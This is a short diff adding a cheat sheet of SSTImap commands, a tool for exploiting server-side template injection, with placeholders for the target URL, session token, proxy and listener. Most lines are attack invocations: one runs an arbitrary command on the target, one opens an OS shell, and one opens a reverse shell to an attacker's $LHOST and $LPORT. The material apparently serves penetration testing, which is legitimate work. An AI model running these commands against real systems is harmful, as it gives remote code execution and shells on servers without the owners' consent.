@@ -1,0 +1,12 @@
+sstimap -u "$URL/?name=test"
+sstimap -u "$URL/?name=test" -C "session=$TOKEN"
+sstimap -u "$URL/?name=test" -p http://127.0.0.1:8080
+sstimap -u "$URL/?name=test" -e jinja2
+sstimap -u "$URL/?name=test" -l 3
+sstimap -u "$URL" -c 3 -f
+sstimap -u "$URL/?name=test" -S "$COMMAND"
+sstimap -u "$URL/?name=test" --os-shell
+sstimap -u "$URL/?name=test" -R $LHOST $LPORT
+sstimap -i -u "$URL/?name=test"
+sstimap -u "$URL/?name=*"
+sstimap -u "$URL" -d "name=*"
